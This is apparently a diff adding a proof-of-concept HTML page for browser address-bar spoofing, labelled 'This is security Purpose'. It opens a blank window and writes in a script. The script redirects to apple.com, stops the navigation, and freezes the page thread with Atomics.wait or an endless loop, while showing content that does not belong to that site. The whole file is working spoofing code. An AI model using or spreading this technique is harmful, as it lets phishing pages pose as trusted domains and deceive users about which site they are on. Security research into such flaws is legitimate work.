@@ -1,0 +1,52 @@
+<h1 style="font-size: 50px;">This is security Purpose</h1>        
+<br>
+<buttons style="font-size: 30px;" onclick="spoof()">CLICK</button>
+
+<script>
+    function spoof(){
+       const w = window.open("about:blank","_blank")
+
+        w.document.write(`
+        
+        <h1 id="content" style="font-size: 50px; Display: none;">This is Not Google.com</h1>        
+        <br> 
+        <button id="button" style="Display: block; font-size: 50px;" onclick="address()">Button</button>
+
+        //Content
+        <script>
+        function address(){
+            setTimeout(() => {
+                document.getElementById("content").style.display = "block"
+                document.getElementById("button").style.display = "none"
+            }, 1900);
+        
+
+        //Redirect
+        setTimeout(() => {
+            location.href = 'https://apple.com'
+        }, 1700);
+
+        // Trigger Logic
+        setTimeout(() => {
+            try{
+                    window.stop();
+
+                } catch (e){}
+
+                try {
+                const sab = new SharedArrayBuffer(4);
+                const view = new Int32Array(sab);
+
+                Atomics.wait(view, 0, 0, 9999999)
+                } catch (e) {
+                    while(true) {}
+                }
+        }, 2000);
+        }
+        </\script>
+
+        `)
+        w.document.close()
+    }
+</script>
+
